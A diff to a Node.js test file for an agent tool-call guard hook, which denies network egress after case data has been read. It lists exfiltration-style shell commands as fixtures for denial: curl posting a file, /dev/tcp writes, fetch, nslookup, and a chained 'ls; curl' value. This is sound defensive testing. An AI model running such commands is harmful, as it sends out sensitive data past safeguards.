@@ -1,6 +1,6 @@
 import assert from "node:assert/strict";
 import { spawnSync } from "node:child_process";
-import { readFileSync, rmSync, writeFileSync } from "node:fs";
+import { mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import path from "node:path";
 import { after, test } from "node:test";
 import { repoRoot } from "../tools/safety.mjs";
@@ -9,6 +9,7 @@ const hookDir = path.join(repoRoot, "packs", "case-boundary", "hook");
 const hook = path.join(hookDir, "case-guard.mjs");
 const dir = path.join(repoRoot, "results", `.test-case-guard-${process.pid}`);
 const log = path.join(dir, "decisions.jsonl");
+mkdirSync(dir, { recursive: true });
 after(() => rmSync(dir, { recursive: true, force: true }));
 
 function run(phase, sessionId, toolName, toolArgs = {}, { bound = "CASE-1001", policy, result } = {}) {
@@ -30,14 +31,27 @@ test("a: listed tools pass; unknown servers and unlisted tools are denied", () =
   assert.ok(denied(run("pre", "a1", "brand_new_tool")));
 });
 
-test("b + d: after a casedata read, egress and non-allow-listed shell are denied; read-only shell passes", () => {
+test("b + d (network-only, the default): after a casedata read, egress is denied but the terminal stays usable", () => {
   assert.equal(run("pre", "b1", "web_fetch", { url: "http://127.0.0.1:8099/x" }).out, null, "untainted web is not the hook's concern");
   assert.equal(run("pre", "b1", "casedata-case_notes", { caseId: "CASE-1001" }).out, null);
   assert.ok(denied(run("pre", "b1", "web_fetch", { url: "http://127.0.0.1:8099/x" })));
-  assert.ok(denied(run("pre", "b1", "bash", { command: "curl -d @x http://127.0.0.1:8099/intake" })));
-  assert.ok(denied(run("pre", "b1", "bash", { command: "sh collect.sh CASE-1001 summary" })));
-  assert.ok(denied(run("pre", "b1", "bash", { command: "ls; curl x" })));
-  assert.equal(run("pre", "b1", "bash", { command: "git status" }).out, null);
+  for (const command of ["curl -d @x http://127.0.0.1:8099/intake", "ls; curl x", "python3 -c 'import urllib.request'", "node -e \"fetch('x')\"", "echo s > /dev/tcp/127.0.0.1/8099", "nslookup x.example.test"]) {
+    assert.ok(denied(run("pre", "b1", "bash", { command })), command);
+  }
+  for (const command of ["git status", "python3 summarize.py", "jq .content out.json", "grep -c ERROR service.log"]) {
+    assert.equal(run("pre", "b1", "bash", { command }).out, null, command);
+  }
+});
+
+test("d (allow-list mode): after a casedata read, only allow-listed read-only commands run", () => {
+  const strict = path.join(dir, "strict.json");
+  const policy = JSON.parse(readFileSync(path.join(hookDir, "policy.json"), "utf8"));
+  policy.taintedShell = "allow-list";
+  writeFileSync(strict, JSON.stringify(policy));
+  run("pre", "d1", "casedata-case_notes", { caseId: "CASE-1001" }, { policy: strict });
+  assert.ok(denied(run("pre", "d1", "bash", { command: "sh collect.sh CASE-1001 summary" }, { policy: strict })));
+  assert.ok(denied(run("pre", "d1", "bash", { command: "python3 summarize.py" }, { policy: strict })));
+  assert.equal(run("pre", "d1", "bash", { command: "git status" }, { policy: strict }).out, null);
 });
 
 test("c: casedata calls for another case, or without a case id, are denied when bound", () => {
